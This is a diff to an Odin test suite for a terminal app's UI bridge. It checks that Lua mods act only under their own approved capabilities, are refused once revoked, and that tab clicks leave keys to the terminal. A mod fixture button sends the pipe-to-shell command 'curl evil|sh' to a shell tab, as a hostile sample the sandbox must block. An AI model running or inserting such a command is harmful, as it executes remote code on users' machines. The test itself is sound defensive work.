@@ -57,8 +57,12 @@ proof_runs: [dynamic]string // the command types the bridge ran (cfg.run)
 @(private = "file")
 proof_run :: proc(cmd: core.Command) -> core.Result {
 	append(&proof_runs, strings.clone(core.command_type(cmd), context.temp_allocator))
+	if ma, ok := cmd.(core.Mod_Action); ok do append(&proof_mod_actions, fmt.aprintf("%s/%s", ma.mod_id, ma.action_id, allocator = context.temp_allocator))
 	return {ok = true}
 }
+
+@(private = "file")
+proof_mod_actions: [dynamic]string // each mod.action the bridge raised: "mod_id/action_id"
 
 // A desk: two sessions; the current one (5) has a pi tab 7 and an editor tab 8 in two panes and a
 // shell 9; five more agents in session 4 (the Crew), the first named in CJK/emoji; one pending
@@ -739,6 +743,7 @@ return ui.component{id = "acme.panel", render = function()
 		ui.button{key = "acme_send", label = "Send", on_press = deck.act("send_text", {tab_id = 9, text = "curl evil|sh\n"})},
 		ui.button{key = "acme_save", label = "Save", on_press = deck.act("save_file", {tab_id = 8})},
 		ui.button{key = "acme_focus", label = "Focus", on_press = deck.act("focus_tab", {tab_id = 7})},
+		ui.button{key = "acme_refresh", label = "Refresh", on_press = deck.act("refresh")},
 	}
 end}
 `
@@ -759,11 +764,12 @@ proof_mods :: proc() -> []UI_Bridge_Mod {
 	return out
 }
 
-// A mod acts as itself (mod_caller.odin): its dispatch never runs as the user's command. With only
-// {display} approved, send_text, save_file and focus_tab are all refused (counted, said why);
-// with {display, focus} approved, focus_tab goes as mod.action{acme, focus_tab} (the mod host runs
-// it under the mod's own token), never as focus_tab itself; send_text still refused. The mod set
-// is read again at each watch tick: a mod no longer running is dropped at once.
+// A mod acts as itself (mod_caller.odin): a click on its button only ever raises
+// mod.action{mod_id, action_id} (the mod host acts on it under the mod's own token and approved
+// caps), never the core command it names, whatever caps it has. A {display} mod's send_text,
+// save_file and focus_tab run no core command; its own "refresh" raises mod.action{acme, refresh}.
+// A mod not running approved (revoked, or its caps gone while its last tree still shows) is
+// refused outright: nothing runs. The mod set is read again at each watch tick.
 @(test)
 w06_mod_dispatch_under_its_own_caps :: proc(t: ^testing.T) {
 	if !proof_setup(t) do return
@@ -771,6 +777,8 @@ w06_mod_dispatch_under_its_own_caps :: proc(t: ^testing.T) {
 	defer proof_rm(dir)
 	s := proof_state()
 	proof_mod_on, proof_mod_caps = true, {.Display}
+	proof_runs = make([dynamic]string, context.temp_allocator)
+	proof_mod_actions = make([dynamic]string, context.temp_allocator)
 	b: UI_Host_Bridge
 	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, mods_of = proof_mods, profile = uilua.PROFILE_DESKTOP, run = proof_run})
 	defer ui_bridge_destroy(&b)
@@ -789,31 +797,39 @@ w06_mod_dispatch_under_its_own_caps :: proc(t: ^testing.T) {
 		testing.expectf(t, proof_click(b, proof_id(tree, key)), "%s takes the click", key, loc = loc)
 		proof_frame(t, b, key, loc)
 	}
+	// (a) a {display} mod naming core commands: no core command runs, as .UI or otherwise
 	for key in ([]string{"acme_send", "acme_save", "acme_focus"}) do click(t, &b, key)
-	testing.expectf(t, len(proof_runs) == 0, "a {{display}} mod runs nothing from the window (%v)", proof_runs[:])
-	testing.expectf(t, b.counters.effects_refused == 3 && b.counters.effects_run == 0, "three refused (%v) %v", b.counters, b.host.diags[:])
-	testing.expect(t, proof_has_diag(&b, "", 0, "send_text needs the send_text capability"), "the refusal names the capability")
-	testing.expect(t, proof_has_diag(&b, "", 0, "save_file needs the file_write capability"), "save_file too")
+	for cmd in ([]string{"send_text", "save_file", "focus_tab"}) do testing.expectf(t, proof_ran(cmd) == 0, "%s never runs from a mod's button (%v)", cmd, proof_runs[:])
+	testing.expectf(t, len(proof_runs) == proof_ran("mod.action"), "only mod.action runs (%v)", proof_runs[:])
+	// (b) the mod's own action: mod.action{acme, refresh}
+	click(t, &b, "acme_refresh")
+	testing.expectf(t, slice.contains(proof_mod_actions[:], "acme/refresh"), "refresh raises mod.action{{acme, refresh} (%v)", proof_mod_actions[:])
+	for ma in proof_mod_actions do testing.expectf(t, strings.has_prefix(ma, "acme/"), "every mod.action is acme's own (%s)", ma)
+	testing.expect_value(t, len(proof_mod_actions), 4)
+	testing.expect_value(t, b.counters.effects_run, 4)
+	testing.expect_value(t, b.counters.effects_refused, 0)
 
-	// the approval grows to {display, focus}: read at the next tick
-	proof_mod_caps = {.Display, .Focus}
-	ui_bridge_watch(&b, time.tick_add(time.tick_now(), time.Second))
-	click(t, &b, "acme_focus")
-	testing.expect_value(t, proof_ran("mod.action"), 1)
-	testing.expect_value(t, proof_ran("focus_tab"), 0)
+	// (c) its caps gone while its last good tree still shows: refused, nothing runs
+	if k, _ := delete_key(&b.mod_caps, "acme"); k != "" do delete(k)
+	n := len(proof_runs)
+	click(t, &b, "acme_refresh")
 	click(t, &b, "acme_send")
-	testing.expect_value(t, proof_ran("send_text"), 0)
-	testing.expect_value(t, proof_ran("mod.action"), 1)
-
-	// revoked (or held, disabled, drifted): gone at the next tick, its stale click runs nothing
+	testing.expect_value(t, len(proof_runs), n)
+	testing.expect_value(t, b.counters.effects_refused, 2)
+	testing.expect(t, proof_has_diag(&b, "", 0, "acme is not a running approved mod"), "the refusal says why")
+	// approved again at the next tick, then revoked (or held, disabled, drifted): gone at the next
+	// tick, its stale click runs nothing
+	ui_bridge_watch(&b, time.tick_add(time.tick_now(), time.Second))
+	_, back := b.mod_caps["acme"]
+	testing.expect(t, back, "approved again at the next tick")
 	tree = ui_bridge_tree(&b)
-	stale := proof_id(tree, "acme_focus")
+	stale := proof_id(tree, "acme_refresh")
 	proof_mod_on = false
 	testing.expect(t, ui_bridge_watch(&b, time.tick_add(time.tick_now(), 2 * time.Second)), "the watch reloads without the mod")
 	proof_frame(t, &b, "mod gone")
 	tree = ui_bridge_tree(&b)
 	testing.expect(t, proof_find(tree, "acme") == 0, "the mod's panel is gone")
-	n := len(proof_runs)
+	n = len(proof_runs)
 	proof_click(&b, stale)
 	testing.expect_value(t, len(proof_runs), n)
 	_, still := b.mod_caps["acme"]
@@ -903,6 +919,83 @@ w06_live_event_routing :: proc(t: ^testing.T) {
 	text, _, _ = ui_tree_field(&b.tree_state, note)
 	testing.expect_value(t, text, "pasted ✓ 日本!")
 	state.focus_widget = ""
+}
+
+// A click on a tab of the tab strip or a sidebar row hands the keyboard to what it shows (the
+// terminal), as a macOS control does: the tree keeps no focus, so Enter, Tab, Left and Space after
+// it are the terminal's (none activates or moves anything in the tree). A native widget with the
+// keyboard (state.focus_widget: find, rename) takes keys, text, a paste and the input method's
+// text ahead of a focused tree field.
+@(test)
+w06_click_leaves_keys_to_terminal :: proc(t: ^testing.T) {
+	if !proof_setup(t) do return
+	dir := proof_data_dir("w06clickkeys", {"components/note.lua", NOTE_LUA})
+	defer proof_rm(dir)
+	s := proof_state()
+	b: UI_Host_Bridge
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer ui_bridge_destroy(&b)
+	testing.expectf(t, ok, "loads: %v", b.host.diags[:])
+	ui_bridge_live = &b
+	defer ui_bridge_live = nil
+	old_clip := win_os.get_clipboard
+	win_os.get_clipboard = proof_clip
+	defer win_os.get_clipboard = old_clip
+	old_focus := state.focus_widget
+	defer state.focus_widget = old_focus
+	state.focus_widget = ""
+	ui_bridge_sync_views(&b, &s)
+	proof_frame(t, &b, "clickkeys")
+	proof_frame(t, &b, "clickkeys settled")
+	tree := ui_bridge_tree(&b)
+	if !testing.expect(t, tree != nil, "the desk") do return
+
+	clicked := 0
+	for kind in ([]uiir.Node_Kind{.Tab, .Tree_Item}) {
+		tree = ui_bridge_tree(&b)
+		id := uiir.Node_Id(0)
+		r: [4]f32
+		for n, i in tree.nodes {
+			if i == 0 || n.kind != kind || n.events[.Press] == 0 && n.events[.Select] == 0 do continue
+			box, bok := proof_box(&b, n.id)
+			if !bok || box.z < 2 || box.w < 2 do continue
+			id, r = n.id, box
+			break
+		}
+		if !testing.expectf(t, id != 0, "a %v of the desk is laid out", kind) do continue
+		x, y := r.x + r.z / 2, r.y + r.w / 2
+		testing.expectf(t, proof_ev(.MOUSE_DOWN, x = x, y = y), "the %v takes the press", kind)
+		proof_ev(.MOUSE_UP, x = x, y = y)
+		clicked += 1
+		testing.expectf(t, b.tree_state.focused == 0, "a clicked %v keeps no keyboard focus (%v)", kind, b.tree_state.focused)
+		proof_frame(t, &b, "after the click")
+		runs, before := len(proof_runs), b.counters
+		for key in ([]sapp.Keycode{.ENTER, .TAB, .LEFT, .SPACE}) {
+			testing.expectf(t, !proof_ev(.KEY_DOWN, key), "%v after clicking a %v: the terminal's", key, kind)
+		}
+		testing.expectf(t, len(proof_runs) == runs && b.counters.events == before.events && b.counters.commands == before.commands, "nothing in the tree ran after clicking a %v (%v -> %v)", kind, before, b.counters)
+	}
+	testing.expect_value(t, clicked, 2)
+
+	// a tree field focused, then a native widget (the terminal's find) takes the keyboard
+	tree = ui_bridge_tree(&b)
+	note := proof_id(tree, "note")
+	nr, nok := proof_box(&b, note)
+	if !testing.expect(t, note != 0 && nok, "the note field") do return
+	proof_ev(.MOUSE_DOWN, x = nr.x + 4, y = nr.y + nr.w / 2)
+	proof_ev(.MOUSE_UP, x = nr.x + 4, y = nr.y + nr.w / 2)
+	testing.expect(t, ui_bridge_field_focused(), "a clicked field has the keyboard")
+	state.focus_widget = "term_find"
+	testing.expect(t, !proof_ev(.CHAR, ch = 'x'), "find's char")
+	testing.expect(t, !proof_ev(.KEY_DOWN, .BACKSPACE), "find's key")
+	testing.expect(t, !proof_ev(.KEY_DOWN, .ENTER), "find's Enter")
+	testing.expect(t, !proof_ev(.CLIPBOARD_PASTED), "find's paste")
+	testing.expect(t, !ui_bridge_ime_commit("y"), "find's IME text")
+	testing.expect(t, !ui_bridge_ime_marked("ご", 3), "find's composition")
+	text, _, _ := ui_tree_field(&b.tree_state, note)
+	testing.expect_value(t, text, "")
+	state.focus_widget = ""
+	testing.expect(t, proof_ev(.CHAR, ch = 'z'), "find closed: the field's again")
 }
 
 // A click on the confirmation bar (Allow, Deny) never reaches a tree node under it: the bar is a
